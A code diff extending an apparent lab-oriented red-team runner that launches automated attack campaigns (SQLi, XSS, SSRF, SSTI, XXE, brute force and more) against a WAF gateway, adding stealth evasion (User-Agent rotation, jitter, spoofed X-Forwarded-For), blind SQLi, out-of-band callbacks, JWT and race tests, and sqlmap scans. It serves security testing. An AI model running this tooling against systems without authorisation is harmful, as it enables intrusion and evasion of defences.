+            "url": full_url,
+            "status": "unknown",
+            "findings": [],
+        }
+        try:
+            if not wrapper.start_scan(task_id, full_url, options=options or None):
+                entry["error"] = "sqlmapapi refused to start scan"
+                findings.append(entry)
+                wrapper.delete_task(task_id)
+                continue
+            deadline = _time.monotonic() + float(timeout_s)
+            status = ""
+            while _time.monotonic() < deadline:
+                status = str(wrapper.get_scan_status(task_id).get("status") or "")
+                if status == "terminated":
+                    break
+                _time.sleep(2.0)
+            entry["status"] = status or "timeout"
+            data = wrapper.get_scan_data(task_id)
+            entry["findings"] = data.get("data") or []
+            # Log sqlmap (giới hạn 50 dòng cuối để report không phình);
+            # wrapper cũ không có get_scan_log thì bỏ qua, không fail scan.
+            try:
+                entry["log"] = list(wrapper.get_scan_log(task_id))[-50:]
+            except Exception:
+                entry["log"] = []
+        except Exception as exc:
+            entry["error"] = str(exc)
+        finally:
+            wrapper.delete_task(task_id)
+        findings.append(entry)
+    try:
+        wrapper.close()
+    except Exception:
+        pass
+    return findings
 
 
 def run_campaign(
@@ -628,26 +1006,43 @@ def run_campaign(
     surface: str | Path | None = None,
     model: str | Path | None = None,
     quiet: bool = False,
+    chain_mode: str = "auto",
+    chain_length: int = 3,
+    rotate_ua: bool = False,
+    jitter_ms: str | tuple[float, float] | None = None,
+    xff_rotate: bool = False,
+    blind: bool = False,
+    blind_delay: float = 2.0,
+    oob: bool = False,
+    oob_timeout: float = 5.0,
+    logic: bool = False,
+    logic_tests: tuple[str, ...] | str = ("jwt", "csrf", "race", "price", "mass_assignment"),
+    logic_token: str | None = None,
+    logic_concurrency: int = 10,
+    auth: AuthSession | None = None,
+    auth_login: str | None = None,
+    auth_user: str | None = None,
+    auth_pass: str | None = None,
+    auth_token: str | None = None,
+    payload_variants: int = 1,
+    sqlmap: bool = False,
+    sqlmap_url: str = "http://127.0.0.1:8775",
+    sqlmap_max_cases: int = 3,
+    sqlmap_timeout: float = 60.0,
+    sqlmap_user: str | None = None,
+    sqlmap_password: str | None = None,
+    crawl: bool = False,
+    crawl_max_pages: int = 20,
+    crawl_max_depth: int = 2,
+    concurrency: int = 1,
+    retries: int = 0,
+    retry_backoff: float = 0.5,
+    resume: str | None = None,
+    oob_dns_domain: str | None = None,
+    oob_dns_port: int = 53,
+    oob_dns_host: str = "127.0.0.1",
     **kwargs: Any,
 ) -> dict[str, Any]:
-    """Execute an automated Red Team attack campaign against the WAF Gateway.
-
-    Args:
-        mode: Execution mode ('replay', 'live', or 'ai_agent').
-        campaign: Attack family filter ('sqli', 'xss', 'traversal', 'cmd', or 'all').
-        target: Target WAF Gateway base URL (default: 'http://localhost:8000').
-        max_rounds: Maximum mutation rounds per endpoint (default: 4).
-        output: Destination path to save JSON battle report.
-        dry_run: When True, simulates responses locally without sending live HTTP requests.
-        surface: Path to attack_surface.json reconnaissance spec.
-        model: Path to evasion_agent.pt DQN model checkpoint.
-        quiet: Suppress terminal reporting table.
-        **kwargs: Additional alias parameters (e.g. target_url, output_path).
-
-    Returns:
-        Structured dictionary containing summary metrics and per-endpoint battle logs.
-    """
-    # Handle parameter aliases & protect live campaign_report.json from dry-run / pytest overwrites (Phase A4.2)
     target = kwargs.get("target_url", target)
     output = kwargs.get("output_path", output)
     canonical_live_report = (_RUNNER_DIR / "artifacts" / "campaign_report.json").resolve()
@@ -667,57 +1062,229 @@ def run_campaign(
             output_path = candidate_out
 
     _surface_path = Path(surface) if surface else (_RUNNER_DIR / "scenarios" / "attack_surface.json")
-    default_v2 = _RUNNER_DIR / "models" / "pentest_dqn_v2.pt"
-    model_path = Path(model) if model else (default_v2 if default_v2.is_file() else (_RUNNER_DIR / "models" / "evasion_agent.pt"))
+    model_path = Path(model) if model else (_RUNNER_DIR / "models" / "pentest_dqn_v2.pt")
 
     logger.info("Initializing campaign runner [mode=%s, campaign=%s, dry_run=%s]", mode, campaign, dry_run)
 
-    # 1. Initialize Dispatcher
-    dispatcher: Any
-    if dry_run:
-        dispatcher = DryRunDispatcher(mode=mode)
-    else:
-        dispatcher = HttpDispatcher(base_url=target, timeout=6.0)
-
-    # 2. Initialize Evasion Engine & Real Trained Dueling-DQN v2 Advisor
-    engine = EvasionEngine(dispatcher=dispatcher, max_attempts=max_rounds)
-    advisor: Any = None
-    if mode == "ai_agent":
-        if model is None or "pentest_dqn_v2" in str(model_path):
-            v2_adv = PentestDQNAdvisor(model_dir=model_path)
-            advisor = v2_adv if v2_adv.available else DQNEvasionAdvisor(model_path=_RUNNER_DIR / "models" / "evasion_agent.pt")
+    # Stealth: jitter "min-max" (ms) -> tuple giây cho HttpDispatcher.
+    jitter: tuple[float, float] | None = None
+    if jitter_ms:
+        if isinstance(jitter_ms, str):
+            lo_s, _, hi_s = jitter_ms.partition("-")
+            jitter = (float(lo_s or 0) / 1000.0, float(hi_s or lo_s or 0) / 1000.0)
         else:
-            advisor = DQNEvasionAdvisor(model_path=model_path)
+            jitter = (float(jitter_ms[0]) / 1000.0, float(jitter_ms[1]) / 1000.0)
 
-    # 3. Select Target Endpoints (Live OpenAPI Recon -> Surface File -> Canonical Fallback)
-    if surface:
-        synthesizer = OpenAPIPayloadSynthesizer(attack_surface_source=_surface_path)
-        raw_cases = synthesizer.synthesize_test_cases(campaign=campaign)
-        test_cases = filter_test_cases(campaign, test_cases=raw_cases)
-    elif not dry_run:
-        try:
-            recon_report = APIReconAgent(target_base_url=target, timeout=2.5).run()
-            synthesizer = OpenAPIPayloadSynthesizer(attack_surface_source=recon_report.to_dict())
-            raw_cases = synthesizer.synthesize_test_cases(campaign=campaign)
+    dispatcher: Any = None
+    oob_server: OOBCallbackServer | None = None
+    dns_server: DNSCallbackServer | None = None
+    _store: RunStore | None = None
+    _run_id: str | None = None
+    _saved_cases: list[dict[str, Any]] = []
+    _saved_count = [0]
+    _run_completed = False
+
+    def _cleanup_resources() -> None:
+        if dispatcher is not None:
+            dispatcher.close()
+        if oob_server is not None:
+            oob_server.stop()
+        if dns_server is not None:
+            dns_server.stop()
+        if _store is not None and _run_id is not None and not _run_completed:
+            try:
+                _store.update_summary(
+                    _run_id,
+                    {"status": "interrupted", "results_saved": _saved_count[0], "total_cases": len(_saved_cases)},
+                )
+            except Exception:
+                pass
+            try:
+                _store.close()
+            except Exception:
+                pass
+        elif _store is not None and not _run_completed:
+            try:
+                _store.close()
+            except Exception:
+                pass
+
+    # Phiên đăng nhập (tùy chọn): dựng từ flag --auth-* rồi login trước
+    # campaign; mọi request sau đó mang token + cookie phiên tự động.
+    auth_session = auth
+    if auth_session is None and (auth_login or auth_user or auth_pass or auth_token):
+        auth_session = AuthSession(
+            base_url=target,
+            login_path=auth_login or "/api/v1/vulnerable/auth/login/",
+            username=auth_user or "",
+            password=auth_pass or "",
+            token=auth_token,
+        )
+
+    try:
+        if dry_run:
+            dispatcher = DryRunDispatcher(mode=mode)
+        else:
+            dispatcher = HttpDispatcher(
+                base_url=target,
+                timeout=6.0,
+                rotate_ua=rotate_ua,
+                jitter=jitter,
+                xff_rotate=xff_rotate,
+                auth=auth_session,
+                max_retries=retries,
+                retry_backoff_s=retry_backoff,
+            )
+            if auth_session is not None:
+                if dispatcher.login():
+                    logger.info("Auth session: login thành công (token=%s)", bool(auth_session.token))
+                    if logic_token is None and auth_session.token:
+                        logic_token = auth_session.token
+                else:
+                    logger.warning("Auth session: login THẤT BẠI — campaign chạy không xác thực")
+
+        blind_verifier = BlindVerifier(delay_s=blind_delay) if blind else None
+        if oob and not dry_run:
+            oob_server = OOBCallbackServer()
+            oob_server.start()
+
+        # DNS OOB (tùy chọn): cần domain có NS trỏ về listener; không có hạ
+        # tầng đó thì probe DNS không hit được (xem DNSCallbackServer).
+        if oob_dns_domain and not dry_run:
+            try:
+                dns_server = DNSCallbackServer(host=oob_dns_host, port=oob_dns_port, domain=oob_dns_domain)
+                dns_server.start()
+            except Exception as exc:
+                logger.warning("Không khởi động được DNS OOB listener (%s:%d): %s — bỏ qua DNS OOB", oob_dns_host, oob_dns_port, exc)
+                dns_server = None
+
+        engine = EvasionEngine(dispatcher=dispatcher, max_attempts=max_rounds)
+        advisor: PentestDQNAdvisor | None = None
+        if mode == "ai_agent":
+            advisor = PentestDQNAdvisor(model_dir=model_path if model else None)
+
+        resumed_from: str | None = None
+        resumed_results: list[dict[str, Any]] = []
+        resume_full_cases: list[dict[str, Any]] | None = None
+        if resume:
+            _resume_store = RunStore(output_path.parent / "runs.db")
+            try:
+                _old = _resume_store.load_run(resume)
+            finally:
+                _resume_store.close()
+            if _old is None:
+                raise ValueError(f"Không tìm thấy run {resume!r} trong store {output_path.parent / 'runs.db'}")
+            completed_keys = {result_key(r) for r in _old["results"]}
+            resume_full_cases = list(_old["cases"])
+            test_cases = [c for c in resume_full_cases if case_key(c) not in completed_keys]
+            resumed_results = list(_old["results"])
+            resumed_from = resume
+            logger.info(
+                "Resume run %s: %d/%d case đã xong, chạy tiếp %d case",
+                resume, len(resume_full_cases) - len(test_cases), len(resume_full_cases), len(test_cases),
+            )
+        elif surface:
+            synthesizer = OpenAPIPayloadSynthesizer(attack_surface_source=_surface_path)
+            raw_cases = synthesizer.synthesize_test_cases(campaign=campaign, payload_variants=payload_variants)
             test_cases = filter_test_cases(campaign, test_cases=raw_cases)
-        except Exception:
-            if _surface_path.is_file():
-                synthesizer = OpenAPIPayloadSynthesizer(attack_surface_source=_surface_path)
-                test_cases = filter_test_cases(campaign, test_cases=synthesizer.synthesize_test_cases(campaign=campaign))
-            else:
-                test_cases = filter_test_cases(campaign)
-    else:
-        test_cases = filter_test_cases(campaign)
+        elif not dry_run:
+            try:
+                recon_report = APIReconAgent(target_base_url=target, timeout=2.5).run()
+                synthesizer = OpenAPIPayloadSynthesizer(attack_surface_source=recon_report.to_dict())
+                raw_cases = synthesizer.synthesize_test_cases(campaign=campaign, payload_variants=payload_variants)
+                test_cases = filter_test_cases(campaign, test_cases=raw_cases)
+            except Exception:
+                if _surface_path.is_file():
+                    synthesizer = OpenAPIPayloadSynthesizer(attack_surface_source=_surface_path)
+                    test_cases = filter_test_cases(campaign, test_cases=synthesizer.synthesize_test_cases(campaign=campaign, payload_variants=payload_variants))
+                else:
+                    test_cases = filter_test_cases(campaign)
+        else:
+            test_cases = filter_test_cases(campaign)
 
-    # 4. Execute Campaign
-    results: list[dict[str, Any]] = []
-    total_requests = 0
-    blocked_count = 0
-    bypass_count = 0
-    all_latencies: list[float] = []
-    all_threat_scores: list[float] = []
+        # Crawler (tùy chọn): đi theo link cùng host để phát hiện endpoint mà
+        # OpenAPI/file surface bỏ sót; case mới được gộp vào test_cases (dedupe).
+        crawl_report: dict[str, Any] | None = None
+        if crawl and not dry_run and not resume:
+            try:
+                crawler = Crawler(
+                    base_url=target,
+                    client=getattr(dispatcher, "client", None),
+                    auth=auth_session,
+                    max_pages=crawl_max_pages,
+                    max_depth=crawl_max_depth,
+                )
+                crawl_report = crawler.crawl().to_dict()
+                logger.info(
+                    "Crawl: %s trang, %s endpoint",
+                    crawler.stats.pages_visited,
+                    crawler.stats.endpoints_found,
+                )
+                if crawl_report.get("endpoints"):
+                    crawled_cases = OpenAPIPayloadSynthesizer(
+                        attack_surface_source=crawl_report
+                    ).synthesize_test_cases(campaign=campaign, payload_variants=payload_variants)
+                    crawled_cases = filter_test_cases(campaign, test_cases=crawled_cases)
+                    seen_keys = {
+                        (c.get("endpoint"), c.get("method"), c.get("family"), c.get("param_name"), str(c.get("baseline_payload")))
+                        for c in test_cases
+                    }
+                    for c in crawled_cases:
+                        key = (c.get("endpoint"), c.get("method"), c.get("family"), c.get("param_name"), str(c.get("baseline_payload")))
+                        if key not in seen_keys:
+                            seen_keys.add(key)
+                            test_cases.append(c)
+            except Exception as exc:
+                logger.warning("Crawl failed: %s", exc)
+                crawl_report = {"error": str(exc)}
 
-    for case in test_cases:
+        results: list[dict[str, Any]] = []
+        total_requests = 0
+        blocked_count = 0
+        bypass_count = 0
+        all_latencies: list[float] = []
+        all_threat_scores: list[float] = []
+
+        _saved_cases = resume_full_cases if resume_full_cases is not None else test_cases
+        _saved_case_index = {case_key(c): i for i, c in enumerate(_saved_cases)}
+        started_at = datetime.now(timezone.utc).isoformat()
+        try:
+            _store = RunStore(output_path.parent / "runs.db")
+            _run_id = _store.create_run(
+                {"campaign": campaign, "mode": mode, "target_url": target, "timestamp": started_at},
+                _saved_cases,
+                resumed_from=resumed_from,
+            )
+            logger.info("Created campaign run %s in store %s", _run_id, output_path.parent / "runs.db")
+            if resumed_results:
+                _copied = 0
+                for _old_res in resumed_results:
+                    _old_idx = _saved_case_index.get(result_key(_old_res))
+                    if _old_idx is not None:
+                        try:
+                            _store.save_result(_run_id, _old_idx, _old_res)
+                            _copied += 1
+                        except Exception as exc:
+                            logger.debug("Không chép được kết quả cũ vào run mới: %s", exc)
+                _saved_count[0] = _copied
+        except Exception as exc:
+            logger.warning("Không tạo được run trong store: %s", exc)
+            if _store is not None:
+                try:
+                    _store.close()
+                except Exception:
+                    pass
+            _store = None
+            _run_id = None
+    except BaseException:
+        _cleanup_resources()
+        raise
+
+    advisor_lock = threading.Lock() if advisor is not None else None
+    store_lock = threading.Lock()
+    campaign_bias: dict[str, float] = {}
+
+    def _run_one(case: dict[str, Any]) -> dict[str, Any]:
         res = execute_endpoint_test(
             case=case,
             dispatcher=dispatcher,
@@ -725,26 +1292,136 @@ def run_campaign(
             advisor=advisor,
             mode=mode,
             max_rounds=max_rounds,
+            chain_mode=chain_mode,
+            chain_length=chain_length,
+            blind_verifier=blind_verifier,
+            oob_server=oob_server,
+            oob_timeout=oob_timeout,
+            advisor_lock=advisor_lock,
+            dns_server=dns_server,
+            session_bias=campaign_bias,
         )
-        results.append(res)
+        # Ghi tăng dần dưới lock: bảo vệ _store + _saved_count khi concurrency > 1 (A-29).
+        if _store is not None and _run_id is not None:
+            idx = _saved_case_index.get(case_key(case))
+            if idx is not None:
+                with store_lock:
+                    try:
+                        _store.save_result(_run_id, idx, res)
+                        _saved_count[0] += 1
+                    except Exception as exc:
+                        logger.debug("Không lưu được kết quả case vào store: %s", exc)
+        return res
 
-        total_requests += len(res["rounds"])
-        for r in res["rounds"]:
-            if r["is_blocked"]:
-                blocked_count += 1
-            if r.get("latency_ms") is not None:
-                all_latencies.append(r["latency_ms"])
-            if r.get("threat_score") is not None:
-                # Enforce system-wide standard 0-100 scale
-                all_threat_scores.append(float(r["threat_score"]))
+    # Cờ hoàn thành: chỉ True khi khối try chạy hết (không Ctrl-C/crash).
+    try:
+        # Concurrency: >1 thì chạy các case song song bằng thread pool (kết quả
+        # giữ đúng thứ tự case nhờ executor.map); mặc định 1 = tuần tự như cũ.
+        if concurrency and concurrency > 1:
+            workers = max(1, min(int(concurrency), 10))
+            with concurrent.futures.ThreadPoolExecutor(max_workers=workers) as pool:
+                results = list(pool.map(_run_one, test_cases))
+        else:
+            results = [_run_one(c) for c in test_cases]
 
-        if res["success"]:
-            bypass_count += 1
+        for res in results:
+            total_requests += len(res["rounds"])
+            for r in res["rounds"]:
+                if r["is_blocked"]:
+                    blocked_count += 1
+                if r.get("latency_ms") is not None:
+                    all_latencies.append(r["latency_ms"])
+                if r.get("threat_score") is not None:
+                    all_threat_scores.append(float(r["threat_score"]))
 
-    # Cleanup dispatcher
-    dispatcher.close()
+            if res["success"]:
+                bypass_count += 1
 
-    # 5. Compute Campaign Statistics
+        # Kiểm thử logic & nghiệp vụ (JWT/CSRF/Race/Price/Mass-assignment) trên các
+        # endpoint thật từ attack surface — chạy sau vòng đột biến chính.
+        logic_report: dict[str, Any] | None = None
+        sqlmap_report: list[dict[str, Any]] | None = None
+        if logic and not dry_run:
+            try:
+                # Dùng cùng proxy_prefix với dispatcher chính: logic probe phải đi
+                # qua WAF Gateway (/api/proxy) như mọi request khác, nếu không
+                # gateway trả 404 và kết luận logic vô nghĩa.
+                logic_engine = LogicExploitEngine(
+                    base_url=target, timeout=6.0,
+                    proxy_prefix=getattr(dispatcher, "proxy_prefix", "") or "",
+                )
+                # Dedupe theo (method, endpoint): cùng endpoint xuất hiện ở nhiều
+                # case (nhiều family) thì chỉ kiểm thử logic một lần.
+                seen_targets: set[tuple[str, str]] = set()
+                logic_targets: list[dict[str, Any]] = []
+                for c in test_cases:
+                    key = (str(c.get("method", "GET")).upper(), str(c.get("endpoint", "/")))
+                    if key in seen_targets:
+                        continue
+                    seen_targets.add(key)
+                    logic_targets.append(
+                        {
+                            "endpoint": key[1],
+                            "method": key[0],
+                            "json_data": c.get("extra_fields", {}) or {},
+                        }
+                    )
+                wanted_tests = (
+                    tuple(t.strip() for t in logic_tests.split(",")) if isinstance(logic_tests, str) else tuple(logic_tests)
+                )
+                logic_report = asyncio.run(
+                    logic_engine.run_logic_suite(
+                        logic_targets,
+                        tests=wanted_tests,
+                        token=logic_token,
+                        concurrency=logic_concurrency,
+                    )
+                )
+            except Exception as exc:
+                logger.warning("Logic suite failed: %s", exc)
+                logic_report = {"error": str(exc)}
+
+        # sqlmap (tùy chọn): quét sâu các case SQLi bằng sqlmapapi daemon.
+        # Daemon không chạy thì chỉ ghi cảnh báo, không fail campaign.
+        if sqlmap and not dry_run:
+            try:
+                sqlmap_report = run_sqlmap_scans(
+                    test_cases,
+                    target,
+                    proxy_prefix=getattr(dispatcher, "proxy_prefix", "") or "",
+                    api_url=sqlmap_url,
+                    max_cases=sqlmap_max_cases,
+                    timeout_s=sqlmap_timeout,
+                    sqlmap_user=sqlmap_user,
+                    sqlmap_password=sqlmap_password,
+                    auth_session=auth_session,
+                    cookies=getattr(getattr(dispatcher, "client", None), "cookies", None),
+                )
+            except Exception as exc:
+                logger.warning("sqlmap step failed: %s", exc)
+                sqlmap_report = [{"error": str(exc)}]
+        _run_completed = True
+    finally:
+        _cleanup_resources()
+
+    if resumed_from is not None and resume_full_cases:
+        # Gộp kết quả cũ + mới theo đúng thứ tự case gốc, tính lại summary.
+        _old_by_key = {result_key(r): r for r in resumed_results}
+        _new_by_key = {result_key(r): r for r in results}
+        _merged: list[dict[str, Any]] = []
+        for _c in resume_full_cases:
+            _k = case_key(_c)
+            if _k in _new_by_key:
+                _merged.append(_new_by_key[_k])
+            elif _k in _old_by_key:
+                _merged.append(_old_by_key[_k])
+        results = _merged
+        total_requests = sum(len(r.get("rounds", [])) for r in results)
+        blocked_count = sum(1 for r in results for rd in r.get("rounds", []) if rd.get("is_blocked"))
+        bypass_count = sum(1 for r in results if r.get("success"))
+        all_latencies = [rd["latency_ms"] for r in results for rd in r.get("rounds", []) if rd.get("latency_ms") is not None]
+        all_threat_scores = [float(rd["threat_score"]) for r in results for rd in r.get("rounds", []) if rd.get("threat_score") is not None]
+
     total_endpoints = len(results)
     bypass_rate_pct = round((bypass_count / total_endpoints * 100.0), 2) if total_endpoints > 0 else 0.0
     avg_latency = round(sum(all_latencies) / len(all_latencies), 2) if all_latencies else 0.0
@@ -766,12 +1443,53 @@ def run_campaign(
         "target_url": target,
         "dry_run": dry_run,
         "max_rounds": max_rounds,
-        "timestamp": datetime.now(timezone.utc).isoformat(),
+        "timestamp": started_at,
         "summary": summary,
+        "stealth": {
+            "rotate_ua": rotate_ua,
+            "jitter_ms": jitter_ms,
+            "xff_rotate": xff_rotate,
+        },
+        "chain_mode": chain_mode,
+        "chain_length": chain_length,
+        "blind": blind,
+        "oob": oob,
+        "oob_dns": {"domain": oob_dns_domain, "port": oob_dns_port, "host": oob_dns_host} if oob_dns_domain else None,
+        "logic_tests": logic_report,
+        "payload_variants": payload_variants,
+        "sqlmap": sqlmap_report,
+        "crawl": crawl_report,
+        "concurrency": concurrency,
+        "retries": retries,
+        "resumed_from": resumed_from,
         "results": results,
     }
 
-    # 6. Save JSON Report
+    # Lưu run vào store (SQLite) để xem lịch sử + resume sau này. Dry-run
+    # cũng lưu (store nằm cạnh output_path, trong pytest là thư mục tạm).
+    # Run đã tạo trước campaign (create_run) + ghi tăng dần: chỉ cập nhật
+    # summary + kết quả đã gộp; nếu tạo trước thất bại thì lưu mới như cũ.
+    run_id: str | None = None
+    try:
+        if _store is not None and _run_id is not None:
+            try:
+                _store.update_run(_run_id, report)
+                run_id = _run_id
+                report["run_id"] = run_id
+                logger.info("Updated campaign run %s in store %s", run_id, output_path.parent / "runs.db")
+            finally:
+                _store.close()
+        else:
+            fallback_store = RunStore(output_path.parent / "runs.db")
+            try:
+                run_id = fallback_store.save_run(report, _saved_cases, resumed_from=resumed_from)
+                report["run_id"] = run_id
+                logger.info("Saved campaign run %s to store %s", run_id, output_path.parent / "runs.db")
+            finally:
+                fallback_store.close()
+    except Exception as exc:
+        logger.warning("Không lưu được run vào store: %s", exc)
+
     try:
         output_path.parent.mkdir(parents=True, exist_ok=True)
         with output_path.open("w", encoding="utf-8") as f:
@@ -780,7 +1498,6 @@ def run_campaign(
     except Exception as exc:
         logger.error("Failed to write report to %s: %s", output_path, exc)
 
-    # 7. Print Terminal Table
     if not quiet:
         display_terminal_report(report, str(output_path))
 
@@ -792,7 +1509,6 @@ def run_campaign(
 # =============================================================================
 
 def display_terminal_report(report: dict[str, Any], output_file: str) -> None:
-    """Format and print campaign results to standard output."""
     summary = report["summary"]
     results = report["results"]
     mode = report["mode"]
@@ -858,7 +1574,6 @@ def display_terminal_report(report: dict[str, Any], output_file: str) -> None:
         console.print(f"[dim]Báo cáo JSON đã lưu tại: {output_file}[/dim]\n")
 
     except ImportError:
-        # Fallback ASCII table
         print("\n" + "=" * 80)
         print(f" PBL6 RED TEAM CLI RUNNER — CAMPAIGN REPORT {'(DRY-RUN)' if dry_run else ''}")
         print(f" Chế độ: {mode} | Chiến dịch: {campaign} | Target: {target}")
@@ -866,7 +1581,12 @@ def display_terminal_report(report: dict[str, Any], output_file: str) -> None:
         print(f"{'#':<3} | {'METHOD':<6} | {'ENDPOINT':<32} | {'VULN':<16} | {'RESULT':<8} | {'ROUNDS':<6} | {'THREAT SCORE':<12}")
         print("-" * 80)
         for idx, item in enumerate(results, start=1):
-            res_str = "BYPASS" if item["success"] else "BLOCKED"
+            if item["success"]:
+                res_str = "BYPASS"
+            elif item["rounds"] and item["rounds"][-1].get("status_code") == 0:
+                res_str = "ERROR"
+            else:
+                res_str = "BLOCKED"
             score_str = f"{item['final_threat_score']:.1f}/100" if item["final_threat_score"] is not None else "N/A"
             print(f"{idx:<3} | {item['method']:<6} | {item['endpoint']:<32} | {item['family']:<16} | {res_str:<8} | {item['total_rounds']:<6} | {score_str:<12}")
         print("-" * 80)
@@ -880,7 +1600,6 @@ def display_terminal_report(report: dict[str, Any], output_file: str) -> None:
 # =============================================================================
 
 def build_arg_parser() -> argparse.ArgumentParser:
-    """Construct command-line argument parser."""
     parser = argparse.ArgumentParser(
         prog="python attack-lab/runner.py",
         description="PBL6 Red Team CLI Runner: Automated WAF Attack Campaigns & Adversarial Testing",
@@ -890,13 +1609,13 @@ def build_arg_parser() -> argparse.ArgumentParser:
         "-m", "--mode",
         choices=["replay", "live", "ai_agent"],
         default="ai_agent",
-        help="Chế độ thực thi: 'replay' (chạy lại payload gốc), 'live' (bắn trực tiếp), 'ai_agent' (đột biến né tránh thích ứng).",
+        help="Chế độ thực thi: 'replay', 'live', 'ai_agent'.",
     )
     parser.add_argument(
         "-c", "--campaign",
-        choices=["sqli", "xss", "traversal", "cmd", "all"],
+        choices=["sqli", "xss", "traversal", "cmd", "ssrf", "bola", "mass_assignment", "data_exposure", "ssti", "xxe", "upload", "brute", "all"],
         default="all",
-        help="Loại tấn công cần kiểm thử: 'sqli', 'xss', 'traversal', 'cmd', hoặc 'all'.",
+        help="Loại tấn công cần kiểm thử.",
     )
     parser.add_argument(
         "-t", "--target",
@@ -918,31 +1637,246 @@ def build_arg_parser() -> argparse.ArgumentParser:
         "-d", "--dry-run",
         action="store_true",
         default=False,
-        help="Chạy mô phỏng cục bộ không gửi HTTP thực tế (phù hợp kiểm thử offline/CI).",
+        help="Chạy mô phỏng cục bộ không gửi HTTP thực tế.",
     )
     parser.add_argument(
         "-s", "--surface",
-        default=str(_RUNNER_DIR / "scenarios" / "attack_surface.json"),
-        help="Đường dẫn file đặc tả trinh sát bề mặt tấn công attack_surface.json.",
+        default=None,
+        help="Đường dẫn file đặc tả trinh sát bề mặt tấn công (mặc định None để chạy live APIReconAgent).",
     )
     parser.add_argument(
         "--model",
-        default=str(_RUNNER_DIR / "models" / "evasion_agent.pt"),
-        help="Đường dẫn checkpoint PyTorch mô hình DQN né tránh WAF.",
+        default=None,
+        help="Đường dẫn checkpoint/thư mục mô hình Pentest DQN v2 (mặc định None -> pentest_dqn_v2.pt).",
     )
     parser.add_argument(
         "-q", "--quiet",
         action="store_true",
         default=False,
-        help="Tắt hiển thị bảng kết quả ra terminal (chỉ xuất JSON report).",
+        help="Tắt hiển thị bảng kết quả ra terminal.",
+    )
+    parser.add_argument(
+        "--chain",
+        choices=["auto", "off"],
+        default="auto",
+        help="Ghép chuỗi biến đổi: 'auto' thử chain khi chặn liên tiếp >= 2 lần hoặc hết kỹ thuật đơn, 'off' chỉ đột biến đơn.",
+    )
+    parser.add_argument(
+        "--chain-length",
+        type=int,
+        default=3,
+        help="Số kỹ thuật tối đa trong một chuỗi chain.",
+    )
+    parser.add_argument(
+        "--rotate-ua",
+        action="store_true",
+        default=False,
+        help="Stealth: xoay User-Agent mỗi request từ pool trình duyệt thật.",
+    )
+    parser.add_argument(
+        "--jitter-ms",
+        default=None,
+        help="Stealth: trễ ngẫu nhiên trước mỗi request, dạng 'MIN-MAX' (ms), vd '50-300'.",
+    )
+    parser.add_argument(
+        "--xff-rotate",
+        action="store_true",
+        default=False,
+        help="Stealth (lab-only): xoay header X-Forwarded-For bằng IP riêng ngẫu nhiên.",
+    )
+    parser.add_argument(
+        "--blind",
+        action="store_true",
+        default=False,
+        help="Kiểm chứng mù time-based blind (SLEEP/pg_sleep) cho các case SQLi chưa bypass.",
+    )
+    parser.add_argument(
+        "--blind-delay",
+        type=float,
+        default=2.0,
+        help="Độ trễ (giây) yêu cầu trong payload time-based blind.",
+    )
+    parser.add_argument(
+        "--oob",
+        action="store_true",
+        default=False,
+        help="Kiểm chứng ngoại băng: chạy callback server local, probe SSRF bằng URL callback.",
+    )
+    parser.add_argument(
+        "--oob-timeout",
+        type=float,
+        default=5.0,
+        help="Thời gian chờ hit callback OOB (giây) sau mỗi probe.",
+    )
+    parser.add_argument(
+        "--oob-dns-domain",
+        default=None,
+        help="Bật DNS OOB: domain dùng cho probe (vd oob.example.com) — CẦN NS record trỏ về máy chạy listener, nếu không probe không hit được.",
+    )
+    parser.add_argument(
+        "--oob-dns-port",
+        type=int,
+        default=53,
+        help="Cổng UDP của DNS OOB listener (53 cần quyền root/admin; test dùng cổng cao).",
+    )
+    parser.add_argument(
+        "--oob-dns-host",
+        default="127.0.0.1",
+        help="Địa chỉ bind của DNS OOB listener (mặc định 127.0.0.1).",
+    )
+    parser.add_argument(
+        "--logic",
+        action="store_true",
+        default=False,
+        help="Chạy bộ kiểm thử logic & nghiệp vụ (JWT/CSRF/Race/Price/Mass-assignment) sau campaign.",
+    )
+    parser.add_argument(
+        "--logic-tests",
+        default="jwt,csrf,race,price,mass_assignment",
+        help="Danh sách test logic, phân tách bằng dấu phẩy.",
+    )
+    parser.add_argument(
+        "--logic-token",
+        default=None,
+        help="JWT hợp lệ (nếu có) để đối chiếu các biến thể giả mạo.",
+    )
+    parser.add_argument(
+        "--logic-concurrency",
+        type=int,
+        default=10,
+        help="Số request đồng thời cho kiểm thử race condition.",
+    )
+    parser.add_argument(
+        "--auth-login",
+        default=None,
+        help="Đường dẫn endpoint login (vd /api/v1/vulnerable/auth/login/); kèm --auth-user/--auth-pass để login trước campaign.",
+    )
+    parser.add_argument(
+        "--auth-user",
+        default=None,
+        help="Tài khoản dùng để login trước campaign.",
+    )
+    parser.add_argument(
+        "--auth-pass",
+        default=None,
+        help="Mật khẩu dùng để login trước campaign.",
+    )
+    parser.add_argument(
+        "--auth-token",
+        default=None,
+        help="Token tĩnh (Bearer) dùng cho mọi request, không cần login.",
+    )
+    parser.add_argument(
+        "--payload-variants",
+        type=int,
+        default=1,
+        help="Số biến thể payload tối đa cho mỗi (endpoint, param, family) lấy từ thư viện payload (1 = chỉ baseline).",
+    )
+    parser.add_argument(
+        "--sqlmap",
+        action="store_true",
+        default=False,
+        help="Quét sâu các case SQLi bằng sqlmapapi daemon (cần chạy `sqlmapapi -s` trước; daemon không chạy thì chỉ cảnh báo).",
+    )
+    parser.add_argument(
+        "--sqlmap-url",
+        default="http://127.0.0.1:8775",
+        help="URL của sqlmapapi daemon.",
+    )
+    parser.add_argument(
+        "--sqlmap-max-cases",
+        type=int,
+        default=3,
+        help="Số case SQLi tối đa gửi cho sqlmap.",
+    )
+    parser.add_argument(
+        "--sqlmap-timeout",
+        type=float,
+        default=60.0,
+        help="Thời gian chờ tối đa (giây) cho mỗi scan sqlmap.",
+    )
+    parser.add_argument(
+        "--sqlmap-user",
+        default=None,
+        help="Username Basic auth của sqlmapapi daemon (sqlmap bản mới bắt buộc).",
+    )
+    parser.add_argument(
+        "--sqlmap-password",
+        default=None,
+        help="Password Basic auth của sqlmapapi daemon.",
+    )
+    parser.add_argument(
+        "--crawl",
+        action="store_true",
+        default=False,
+        help="Bổ sung trinh sát bằng crawler: đi theo link cùng host để phát hiện endpoint mà OpenAPI/file surface bỏ sót.",
+    )
+    parser.add_argument(
+        "--crawl-max-pages",
+        type=int,
+        default=20,
+        help="Số trang tối đa crawler ghé thăm.",
+    )
+    parser.add_argument(
+        "--crawl-max-depth",
+        type=int,
+        default=2,
+        help="Độ sâu tối đa crawler đi theo link (0 = chỉ trang chủ).",
+    )
+    parser.add_argument(
+        "--concurrency",
+        type=int,
+        default=1,
